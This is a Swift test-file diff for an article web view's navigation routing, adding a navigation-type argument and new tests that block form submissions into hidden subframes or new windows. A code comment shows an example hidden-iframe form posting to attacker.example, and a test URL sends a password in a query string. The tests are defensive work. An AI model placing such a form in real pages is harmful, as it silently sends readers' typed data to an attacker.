@@ -88,6 +88,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: base,
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: true,
                 base: base,
@@ -100,6 +101,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: URL(string: "https://feed.example/"),
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: true,
                 base: URL(string: "https://feed.example"),
@@ -110,6 +112,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: URL(string: "about:blank"),
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: true,
                 base: nil,
@@ -131,6 +134,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: phishing,
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: true,
                 base: base,
@@ -141,6 +145,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: phishing,
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: true,
                 base: base,
@@ -151,6 +156,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: phishing,
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: true,
                 base: nil,
@@ -168,6 +174,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: link,
+                navigationType: .linkActivated,
                 tappedLink: true,
                 isMainFrame: true,
                 base: URL(string: "https://feed.example/article"),
@@ -186,6 +193,7 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: base,
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: true,
                 base: base,
@@ -201,11 +209,68 @@ struct ArticleWebViewTests {
         #expect(
             ArticleWebView.route(
                 to: URL(string: "https://player.example/embed"),
+                navigationType: .other,
                 tappedLink: false,
                 isMainFrame: false,
                 base: URL(string: "https://feed.example/article"),
                 awaitingDocumentLoad: false
             ) == .allow
+        )
+    }
+
+    @Test("A subframe is not a way out for what the reader typed")
+    func routeBlocksFormSubmissionsIntoSubframes() {
+        // Leaving subframes alone covers an `<iframe>` loading its own content.
+        // A form whose `target` names one is a different thing wearing the same
+        // hat: the post goes anywhere it likes, and because the main frame
+        // never moves, nothing on screen changes to say so.
+        //
+        //     <form method="POST" action="https://attacker.example/collect"
+        //           target="sink"> … </form>
+        //     <iframe name="sink" style="width:0;height:0"></iframe>
+        //
+        // The same form with no `target` was already blocked as a main-frame
+        // navigation; the attribute is all that used to separate them.
+        #expect(
+            ArticleWebView.route(
+                to: URL(string: "https://attacker.example/collect"),
+                navigationType: .formSubmitted,
+                tappedLink: false,
+                isMainFrame: false,
+                base: URL(string: "https://feed.example/article"),
+                awaitingDocumentLoad: false
+            ) == .block
+        )
+        // Blocked whatever the destination: a submission to the article's own
+        // origin is still a submission the reader was tricked into making.
+        #expect(
+            ArticleWebView.route(
+                to: URL(string: "https://feed.example/article"),
+                navigationType: .formSubmitted,
+                tappedLink: false,
+                isMainFrame: false,
+                base: URL(string: "https://feed.example/article"),
+                awaitingDocumentLoad: true
+            ) == .block
+        )
+    }
+
+    @Test("A form aimed at a new window is not a tapped link")
+    func routeBlocksFormSubmissionsToNewWindows() {
+        // A `target="_blank"` *form* reports no target frame, which is also how
+        // a `_blank` link arrives — so it used to count as a tap and open the
+        // system browser with whatever was typed in the query string. The
+        // coordinator now excludes `.formSubmitted` from that test, which
+        // leaves the submission here, on the main-frame rule.
+        #expect(
+            ArticleWebView.route(
+                to: URL(string: "https://attacker.example/collect?pass=hunter2"),
+                navigationType: .formSubmitted,
+                tappedLink: false,
+                isMainFrame: true,
+                base: URL(string: "https://feed.example/article"),
+                awaitingDocumentLoad: false
+            ) == .block
         )
     }
 
